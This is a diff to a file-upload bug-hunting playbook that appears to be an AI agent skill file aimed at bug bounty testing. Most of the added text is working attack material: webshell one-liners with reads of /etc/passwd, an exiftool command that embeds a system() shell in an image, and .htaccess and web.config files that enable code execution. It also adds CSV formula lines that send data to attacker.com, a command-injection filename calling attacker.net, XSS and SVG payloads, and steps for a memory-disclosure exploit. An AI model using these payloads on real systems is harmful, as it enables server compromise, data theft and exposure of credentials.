@@ -1,5 +1,6 @@
 ---
 name: hunt-file-upload
+sources: github, hackerone_public
 description: "Hunt file upload bugs — RCE via webshell, XSS via SVG/HTML, SSRF via XXE in DOCX, path traversal via filename. Bypass tables (10 techniques): double extension (shell.php.jpg if server checks last ext only), magic bytes spoofing (PNG header on PHP), null byte (shell.php\0.jpg), case (PHP, .Php, .pHP), .htaccess upload to enable execution, SVG with <script>, HTML/SVG XSS, DOCX with embedded XXE, ZIP slip (../../../etc/passwd in archive), polyglot files. Detection: any /upload, /avatar, /profile-picture, /attachment, /import endpoint. Test: upload PHP/JSP/ASPX shells, request via direct URL, check response. Validate: actual code execution (whoami output) for RCE; reflected XSS in profile-photo URL. Use when testing file upload features, avatar/attachment endpoints, import/export functions, XML/DOCX/ZIP processors. Real paid examples."
 ---
 
@@ -36,6 +37,74 @@ filename=shell.phtml, shell.pHp, shell.php5   → extension variants
 | PDF | `25 50 44 46` |
 | ZIP/DOCX/XLSX | `50 4B 03 04` |
 
+### Types of Upload Validation (Identify What You're Up Against)
+
+1. **Client-Side** — JavaScript checks extension before form submit. Bypass: intercept with proxy, modify the request.
+2. **File Name / Extension** — Server checks extension via blacklist or whitelist. Bypass: extension variants, double extension, null byte.
+3. **Content-Type / MIME** — Server checks the `Content-Type` header. Bypass: change to `image/jpeg` or `image/png`.
+4. **Content-Length** — Server rejects files above a size threshold. Bypass: use the smallest payload possible (`<?=`$_GET[x]`?>`).
+5. **Image Header / Magic Bytes** — Server calls `getimagesize()` or reads file header. Bypass: prepend valid magic bytes to shell code.
+
+Always try stacked bypasses — combine extension + MIME + magic bytes in a single request.
+
+### CSV Injection
+If CSV files are accepted, formula injection can trigger on export:
+```csv
+"=HYPERLINK("http://attacker.com/"+A1,"Click here")"
+"=CMD('/C calc')"               # Windows — DDE execution
+"=COM.MICROSOFT.WEBSERVICE("http://attacker.com/?d="&A1)"  # OOB exfil
+```
+
+### Extension Variants by Platform
+
+| Platform | Executable Extensions |
+|---|---|
+| PHP | `.php`, `.phtml`, `.phps`, `.pht`, `.php2`, `.php3`, `.php4`, `.php5`, `.shtml`, `.phar`, `.pgif`, `.inc` |
+| ASP/.NET | `.asp`, `.aspx`, `.cer`, `.asa`, `.ashx`, `.asmx` |
+| JSP | `.jsp`, `.jspx`, `.jsw`, `.jsv`, `.jspf` |
+| ColdFusion | `.cfm`, `.cfml`, `.cfc`, `.dbm` |
+| Case randomization | `.pHp`, `.pHP5`, `.PhAr`, `.AsAx` |
+
+### Whitelist Bypass — Extension Append Tricks
+When the server whitelists `.jpg` but blocks `.php`, try appending after the allowed extension:
+```
+file.jpg.php          # double extension
+file.php.jpg          # swapped order
+file.php.blah123jpg   # random suffix
+file.php%00.jpg       # null byte truncation
+file.php\x00.jpg      # hex null byte
+file.php%00           # null byte only
+file.php%20           # space
+file.php%0d%0a.jpg    # CRLF
+file.php.....         # dots / path truncation
+file.php/             # trailing slash
+file.php.\            # dot-backslash
+file.php#.png         # fragment
+file.                 # trailing dot
+.html                 # just html
+```
+
+### Filename Injection Attacks
+Malicious filenames can trigger vulnerabilities during processing or reflection:
+- **Command injection**: `; sleep 10;.jpg` or `|ping -c 10 attacker.net|.png`
+- **LFI/Traversal**: `../../../etc/passwd/logo.png`
+- **SQL injection**: `'sleep(10)-- -.jpg` or `' OR '1'='1`.jpg`
+- **DoS**: extremely long filename `AAAA...AAA999.png` (path buffer exhaustion)
+
+### OpenRedirection via SVG
+```xml
+<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<svg onload="window.location='https://attacker.com'"
+     xmlns="http://www.w3.org/2000/svg">
+  <rect width="300" height="100" style="fill:rgb(0,0,255);" />
+</svg>
+```
+
+### Pixel Flood / DoS via Image
+Upload an image with extreme dimensions to exhaust server memory:
+- [lottapixel.jpg](https://github.com/fuzzdb-project/fuzzdb/blob/master/attack/file-upload/malicious-images/lottapixel.jpg)
+- Craft JPEG/PNG with dimensions like 65535x65535 pixels
+
 ### Stored XSS via SVG
 ```xml
 <?xml version="1.0"?>
@@ -44,9 +113,88 @@ filename=shell.phtml, shell.pHp, shell.php5   → extension variants
 </svg>
 ```
 
+### XSS via Filename
+Set the filename itself to an XSS payload:
+```
+filename="<svg onload=alert(document.domain)>.jpg"
+filename="58832_300x300.jpg<svg onload=confirm()>"
+```
+
+### XSS via GIF
+```js
+GIF89a/*<svg/onload=alert(1)>*/=alert(document.domain)//;
+```
+
+### PHP Short Payload (Content-Length Bypass)
+When file size is restricted, use PHP short open tag:
+```php
+<?=`$_GET[x]`?>
+```
+Note: requires `short_open_tag=On` in php.ini (default: On). Access as:
+```
+https://target.com/uploads/shell.php?x=cat+/etc/passwd
+```
+
+### Metadata Shell via ExifTool
+Embed PHP code in image metadata to bypass content validation:
+```bash
+exiftool -Comment='<?php system($_GET["cmd"]); ?>' innocent.jpg
+mv innocent.jpg innocent.php.jpg
+```
+
+### Configuration File Upload
+
+**.htaccess (Apache) — enable execution on arbitrary extensions:**
+```
+AddType application/x-httpd-php .png
+```
+Upload this as `.htaccess`, then upload `shell.png` containing PHP code. Apache will execute it as PHP. More `.htaccess` shells: [htshells](https://github.com/wireghoul/htshells)
+
+**WAF bypass tip:** If `.php` is blocked, try `/?file==xx.php` — double-equals can bypass some WAF rules.
+
+### EXIF Geo Data Not Stripped
+
+Uploaded images may retain EXIF geolocation data, revealing the user's precise location, device name, software version, and other metadata. This is both a privacy issue and a recon opportunity.
+
+**How to test:**
+1. Download sample images with EXIF data (e.g., from [exif-samples](https://github.com/ianare/exif-samples/tree/master/jpg))
+2. Upload the image to the target application
+3. Get the uploaded image URL
+4. Check EXIF data using [exif.regex.info](http://exif.regex.info) or `exiftool`:
+   ```bash
+   exiftool downloaded_uploaded_image.jpg
+   ```
+
+If geolocation, device info, or software version is still present, the app doesn't strip EXIF metadata. This can be chained with IDOR to map user locations (see [HackerOne #906907](https://hackerone.com/reports/906907)).
+
+**Additional tools:** [Upload Scanner (Burp)](https://github.com/PortSwigger/upload-scanner), [fuxploider](https://github.com/almandin/fuxploider), [image-upload-exploits](https://github.com/barrracud4/image-upload-exploits)
+
+**web.config (IIS) — enable execution via handler mapping:**
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<configuration>
+  <system.webServer>
+    <handlers>
+      <add name="PHP" path="*.png" verb="GET" type="" modules="FastCgiModule" />
+    </handlers>
+  </system.webServer>
+</configuration>
+```
+Upload as `web.config`, then upload `shell.png` with PHP code.
+
 ---
 
 ## ImageMagick / FFmpeg Exploitation
+
+### ImageMagick Memory Disclosure (Gifoeb)
+```bash
+# Exploit: GIF coder vulnerability (CVE-2017-15277)
+git clone https://github.com/neex/gifoeb
+./gifoeb gen 512x512 dump.gif
+# Upload dump.gif — server returns processed image containing memory pages
+./gifoeb recover previews/* | strings
+# Check for secrets, creds, tokens in leaked memory
+```
 
 ### ImageMagick SSRF / File Read (ImageTragick family + modern variants)
 ```bash
